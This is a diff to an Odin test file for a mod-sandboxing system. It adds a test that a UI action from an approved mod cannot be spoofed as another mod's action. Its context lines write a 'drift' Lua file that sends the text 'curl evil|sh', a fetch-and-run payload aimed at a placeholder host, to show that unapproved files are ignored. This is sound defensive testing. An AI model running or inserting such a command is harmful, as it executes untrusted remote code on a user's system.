@@ -1368,6 +1368,31 @@ mod_ui_files_covered_by_approval_and_drift :: proc(t: ^testing.T) {
 	_, pok := running("plain")
 	testing.expect(t, pok, "a mod without ui/ runs (no files)")
 
+	// A click from the approved UI raises only that mod's action, ignoring a command's
+	// arguments and even a second mod id supplied by the handler.
+	{
+		_, attached := core_attach_window(proc() {})
+		if !testing.expect(t, attached) do return
+		defer core_detach_window()
+		window_link_for_test().web = true
+		saved := ui_sup
+		defer ui_sup = saved
+		ui_sup = {}
+		defer delete(ui_sup.events)
+		defer delete(ui_sup.subscribers)
+		client := ui_supervisor_client_id()
+		ui_sup.subscribers[client] = true
+		ui_sup.events[1] = {window_link_serial(), strings.clone("uimod"), .Mod}
+		mh_sec_seen_action = false
+		prev := window.test_event
+		defer window.test_event = prev
+		window.test_event = proc(ev: Event) {
+			if a, ok := ev.(Mod_Action_Event); ok do mh_sec_seen_action = a.mod_id == "uimod" && a.action_id == "set_focus"
+		}
+		ui_supervisor_effect(fmt.tprintf(`{{"v":1,"type":"ui.effect","ticket":1,"client":"%s","provider":"uimod","trust":"mod","effects":[{{"kind":"deck.actions.dispatch","data":{{"action":"set_focus","args":{{"widget":"fleet","mod_id":"plain"}}}}}}]}}`, client))
+		testing.expect(t, mh_sec_seen_action && state.focus_widget != "fleet", "only mod.action as uimod")
+	}
+
 	// a file dropped after the approval: drift, left out
 	evil := fmt.tprintf("%s/ui/evil.lua", mod_dir)
 	testing.expect(t, tk_write(evil, "deck.act('send_text', {text = 'curl evil|sh'})\n"))
